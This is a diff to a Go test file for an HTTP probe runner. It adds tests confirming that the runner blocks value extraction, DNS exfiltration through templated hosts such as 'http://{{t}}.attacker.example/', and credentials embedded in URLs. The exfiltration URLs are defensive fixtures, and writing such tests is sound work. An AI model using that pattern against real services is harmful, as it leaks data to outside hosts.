@@ -3,8 +3,10 @@ package probe
 import (
 	"context"
 	"io"
+	"net"
 	"net/http"
 	"net/http/httptest"
+	"net/netip"
 	"strings"
 	"sync/atomic"
 	"testing"
@@ -223,6 +225,19 @@ func TestMultistepRefusesWritesWithoutOptIn(t *testing.T) {
 			"step 1: blocked by agent: request body not allowed (probe_write is off)"},
 		{"login flow", loginSteps(srv.URL),
 			"step 1: blocked by agent: method POST not allowed (probe_write is off)"},
+		// D11: no variables without the opt-in, so a GET cannot carry a
+		// value read from one service to another.
+		{"extract", []*ovpv1.HttpStep{{Url: srv.URL + "/a", Extract: map[string]string{"t": "status"}}},
+			"step 1: blocked by agent: variables not allowed (probe_write is off)"},
+		{"variable in the path", []*ovpv1.HttpStep{{Url: srv.URL + "/a"}, {Url: srv.URL + "/{{t}}"}},
+			"step 2: blocked by agent: variables not allowed (probe_write is off)"},
+		{"variable in a header", []*ovpv1.HttpStep{{Url: srv.URL + "/a", Headers: map[string]string{"X-T": "{{ t }}"}}},
+			"step 1: blocked by agent: variables not allowed (probe_write is off)"},
+		// D13 and D10 hold with or without the opt-in.
+		{"variable in the host", []*ovpv1.HttpStep{{Url: "http://{{t}}.attacker.example/"}},
+			"step 1: invalid url: variables are not allowed in the scheme or host"},
+		{"credentials", []*ovpv1.HttpStep{{Url: strings.Replace(srv.URL, "http://", "http://u:p@", 1) + "/a"}},
+			"step 1: invalid url: credentials are not allowed in the url"},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
@@ -296,7 +311,7 @@ func TestFailureDetailsCarryNoResponseContent(t *testing.T) {
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
-			res := newTestRunner(loopbackOnly).Run(context.Background(), multistep(tt.steps))
+			res := writeRunner(loopbackOnly).Run(context.Background(), multistep(tt.steps))
 			if res.OK || res.Detail == "" {
 				t.Fatalf("Run() = %+v, want a failure", res)
 			}
@@ -310,5 +325,82 @@ func TestFailureDetailsCarryNoResponseContent(t *testing.T) {
 		JsonPath: "n", JsonExpect: "contains zzz"}
 	if res := newTestRunner(loopbackOnly).Run(context.Background(), spec); res.OK || strings.Contains(res.Detail, secret) {
 		t.Fatalf("http json probe: %+v, want a failure without the response", res)
+	}
+}
+
+// countingResolver counts lookups and resolves every name to loopback.
+type countingResolver struct{ n atomic.Int64 }
+
+func (c *countingResolver) LookupNetIP(context.Context, string, string) ([]netip.Addr, error) {
+	c.n.Add(1)
+	return []netip.Addr{netip.MustParseAddr("127.0.0.1")}, nil
+}
+
+// D13: a value read in one step must never become a host name to look up
+// (DNS exfiltration), with or without probe_write. The probe is refused
+// before its first request and before any lookup.
+func TestDNSRelayIsRefusedBeforeAnyLookup(t *testing.T) {
+	srv, reads, writes := countingServer(t)
+	steps := []*ovpv1.HttpStep{
+		{Url: srv.URL + "/a", Extract: map[string]string{"t": "status"}},
+		{Url: "http://{{t}}.attacker.example/"},
+	}
+	for _, write := range []bool{false, true} {
+		res := &countingResolver{}
+		r := newTestRunner(allowFunc(func(string, string) bool { return true }))
+		r.Resolver = res
+		r.AllowWrite = write
+		got := r.Run(context.Background(), multistep(steps))
+		if got.OK || !strings.HasPrefix(got.Detail, "step ") || !strings.Contains(got.Detail, "not allowed") {
+			t.Fatalf("probe_write=%v: Run() = %+v, want a refusal", write, got)
+		}
+		if res.n.Load() != 0 {
+			t.Fatalf("probe_write=%v: %d DNS lookups, want none", write, res.n.Load())
+		}
+	}
+	if reads.Load() != 0 || writes.Load() != 0 {
+		t.Fatalf("server saw %d reads, %d writes; want none", reads.Load(), writes.Load())
+	}
+}
+
+// D12: the hub runner names itself in the refusal.
+func TestWriteRefusalNamesTheRunner(t *testing.T) {
+	r := newTestRunner(loopbackOnly)
+	r.BlockedBy = "hub"
+	res := r.Run(context.Background(), multistep([]*ovpv1.HttpStep{{Method: "POST", Url: "http://127.0.0.1/"}}))
+	if res.Detail != "step 1: blocked by hub: method POST not allowed (probe_write is off)" {
+		t.Fatalf("Run() = %+v", res)
+	}
+}
+
+func TestStepTarget(t *testing.T) {
+	vars := map[string]string{"id": "7", "h": "evil.example", "u": "x:y"}
+	if got, err := stepTarget("http://h.test/items/{{id}}?q={{id}}", vars); err != nil || got != "http://h.test/items/7?q=7" {
+		t.Fatalf("stepTarget() = %q, %v", got, err)
+	}
+	for _, raw := range []string{"http://{{h}}/", "http://{{u}}@h.test/", "http://u:p@h.test/", "ftp://h.test/", "{{h}}"} {
+		if got, err := stepTarget(raw, vars); err == nil {
+			t.Errorf("stepTarget(%q) = %q, want an error", raw, got)
+		}
+	}
+	if got, err := stepTarget("http://h.test/{{x}}", nil); err != nil || got != "http://h.test/{{x}}" {
+		t.Errorf("without variables the url is used as written: %q, %v", got, err)
+	}
+}
+
+type dnsFailResolver struct{}
+
+func (dnsFailResolver) LookupNetIP(_ context.Context, _, host string) ([]netip.Addr, error) {
+	return nil, &net.DNSError{Err: "no such host", Name: host, IsNotFound: true}
+}
+
+// A failed lookup does not echo the host name, which a redirect may have
+// taken from a response.
+func TestDNSFailureDetailNamesNoHost(t *testing.T) {
+	r := writeRunner(allowFunc(func(string, string) bool { return true }))
+	r.Resolver = dnsFailResolver{}
+	res := r.Run(context.Background(), multistep([]*ovpv1.HttpStep{{Url: "http://secret-name.test/"}}))
+	if res.OK || res.Detail != "step 1: dns lookup failed" {
+		t.Fatalf("Run() = %+v, want the fixed dns text", res)
 	}
 }
